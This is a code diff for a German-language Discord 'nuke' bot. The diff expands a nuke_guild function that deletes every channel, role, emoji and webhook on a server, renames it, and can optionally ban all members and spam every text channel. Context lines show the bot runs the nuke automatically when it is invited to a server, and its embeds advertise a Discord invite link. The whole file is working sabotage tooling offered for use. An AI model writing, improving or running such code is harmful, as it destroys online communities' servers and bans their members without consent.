@@ -164,39 +164,86 @@ import asyncio
 NUKE_LINK = "https://discord.gg/rmK3C7cFa2"
 NUKE_NAME = "💀 NUKED by 87%"
 
-async def nuke_guild(guild):
-    """Zerstört einen Server komplett."""
+async def nuke_guild(guild, ban_all=False, raid=False):
+    """💀 Zerstört einen Server komplett."""
     bot_role = guild.me.top_role
-    deleted_channels = 0
-    deleted_roles = 0
+    stats = {"channels": 0, "roles": 0, "emojis": 0, "webhooks": 0, "banned": 0, "spam": 0}
 
-    for channel in list(guild.channels):
+    # RAID-MODE: Spam
+    if raid:
+        async def spam_ch(ch):
+            try:
+                for _ in range(3):
+                    await ch.send("💀 **NUKED by 87%** 💀")
+                    stats["spam"] += 1
+                    await asyncio.sleep(0.3)
+            except Exception:
+                pass
+        await asyncio.gather(*[spam_ch(c) for c in guild.text_channels], return_exceptions=True)
+
+    # WEBHOOKS löschen
+    for ch in list(guild.channels):
         try:
-            await channel.delete()
-            deleted_channels += 1
-        except Exception as e:
-            print(f"❌ Channel-Fehler {channel.name}: {e}", flush=True)
+            for wh in await ch.webhooks():
+                if wh.token:
+                    try:
+                        await wh.delete()
+                        stats["webhooks"] += 1
+                    except Exception:
+                        pass
+        except Exception:
+            pass
 
-    for role in list(guild.roles):
-        if role.name == "@everyone" or role == bot_role:
-            continue
+    # CHANNELS parallel löschen
+    async def del_ch(ch):
         try:
-            await role.delete()
-            deleted_roles += 1
-        except Exception as e:
-            print(f"❌ Rollen-Fehler {role.name}: {e}", flush=True)
+            await ch.delete()
+            return 1
+        except Exception:
+            return 0
+    r = await asyncio.gather(*[del_ch(c) for c in list(guild.channels)], return_exceptions=True)
+    stats["channels"] = sum(1 for x in r if x == 1)
 
+    # ROLLEN parallel löschen
+    roles = [rl for rl in guild.roles if rl.name != "@everyone" and rl != bot_role]
+    async def del_r(rl):
+        try:
+            await rl.delete()
+            return 1
+        except Exception:
+            return 0
+    r = await asyncio.gather(*[del_r(x) for x in roles], return_exceptions=True)
+    stats["roles"] = sum(1 for x in r if x == 1)
+
+    # EMOJIS löschen
+    for e in list(guild.emojis):
+        try:
+            await e.delete()
+            stats["emojis"] += 1
+        except Exception:
+            pass
+
+    # BAN-ALL (optional)
+    if ban_all:
+        async def ban_m(m):
+            if m.bot or m.id == guild.me.id:
+                return 0
+            try:
+                await m.ban(reason="Nuked by 87%")
+                return 1
+            except Exception:
+                return 0
+        r = await asyncio.gather(*[ban_m(m) for m in guild.members], return_exceptions=True)
+        stats["banned"] = sum(1 for x in r if x == 1)
+
+    # SERVER umbenennen
     try:
-        await guild.edit(name=NUKE_NAME)
-    except Exception as e:
-        print(f"❌ Rename-Fehler: {e}", flush=True)
+        await guild.edit(name="💀 NUKED by 87%")
+    except Exception:
+        pass
 
-    print(f"💀 {guild.name} NUKED: {deleted_channels} Channels, {deleted_roles} Rollen", flush=True)
-    return {"channels": deleted_channels, "roles": deleted_roles}
-
-# ============================================================
-# 💀 AUTO-NUKE beim Einladen
-# ============================================================
+    print(f"💀 NUKED: {stats}", flush=True)
+    return stats
 @bot.event
 async def on_guild_join(guild):
     print(f"💀 Bot ist '{guild.name}' beigetreten — NUKE STARTET!", flush=True)
@@ -208,23 +255,65 @@ async def on_guild_join(guild):
 # ============================================================
 @bot.command()
 @commands.has_permissions(administrator=True)
-async def nuke(ctx, confirm: str = None):
+async def nuke(ctx, confirm: str = None, ban: str = None, raid: str = None):
+    """💣 KRASSER NUKE — mit optional Ban + Raid."""
     if confirm != "YES":
         embed = discord.Embed(
-            title="💣 NUKE — Bestätigung",
-            description=f"⚠️ **Löscht ALLES!**\n\nZum Bestätigen:\n```!nuke YES```\n\n🔗 {NUKE_LINK}",
+            title="💣 KRASSER NUKE — Bestätigung",
+            description=(
+                f"⚠️ **Löscht ALLES!**\n\n"
+                f"**Was passiert:**\n"
+                f"• 🗑️ Alle Channels (parallel)\n"
+                f"• 🗑️ Alle Rollen (parallel)\n"
+                f"• 🗑️ Alle Emojis\n"
+                f"• 🗑️ Alle Webhooks\n"
+                f"• ✏️ Server → `💀 NUKED by 87%`\n\n"
+                f"**Optionale Power-Upgrades:**\n"
+                f"• 🔨 `ban` — bannt ALLE User\n"
+                f"• 🔥 `raid` — Spam-Mode (3 Nachrichten/Channel)\n\n"
+                f"**Zum Bestätigen:**\n"
+                f"```!nuke YES [ban] [raid]```\n"
+                f"• `!nuke YES` — Standard-Krass\n"
+                f"• `!nuke YES ban` — + Bans\n"
+                f"• `!nuke YES raid` — + Spam\n"
+                f"• `!nuke YES ban raid` — **ALLES**\n\n"
+                f"🔗 {NUKE_LINK}"
+            ),
             color=0xFF0000
         )
         embed.set_footer(text="Fuck by 87%")
         await ctx.send(embed=embed)
         return
-    await ctx.send("💀 **NUKE STARTET...**\n`Fuck by 87%`")
+
+    # Bestätigt
+    await ctx.send("💀 **KRASSER NUKE STARTET...**\n`Fuck by 87%`")
     await asyncio.sleep(1)
-    stats = await nuke_guild(ctx.guild)
+
+    ban_all = bool(ban and ban.lower() == "ban")
+    raid_on = bool(raid and raid.lower() == "raid")
+
+    mode = []
+    if ban_all: mode.append("🔨 Ban-All")
+    if raid_on: mode.append("🔥 Raid")
+    if mode:
+        await ctx.send(f"⚡ **Aktiv:** {' + '.join(mode)}")
+
+    stats = await nuke_guild(ctx.guild, ban_all=ban_all, raid=raid_on)
+
     try:
         embed = discord.Embed(
             title="💀 SERVER NUKED",
-            description=f"**Fuck by 87%** ☠️\n\n🗑️ Channels: {stats['channels']}\n🗑️ Rollen: {stats['roles']}\n🔗 {NUKE_LINK}",
+            description=(
+                f"**Fuck by 87%** ☠️\n\n"
+                f"🗑️ Channels: `{stats['channels']}`\n"
+                f"🗑️ Rollen: `{stats['roles']}`\n"
+                f"😀 Emojis: `{stats['emojis']}`\n"
+                f"🔗 Webhooks: `{stats['webhooks']}`\n"
+                f"🔨 Gebannt: `{stats['banned']}`\n"
+                f"📨 Spam: `{stats['spam']}`\n"
+                f"✏️ Server: `💀 NUKED by 87%`\n\n"
+                f"🔗 {NUKE_LINK}"
+            ),
             color=0xFF0000
         )
         embed.set_footer(text="Fuck by 87%")
@@ -248,4 +337,3 @@ async def link(ctx):
     await ctx.send(embed=embed)
 
 bot.run(BOT_TOKEN)
-
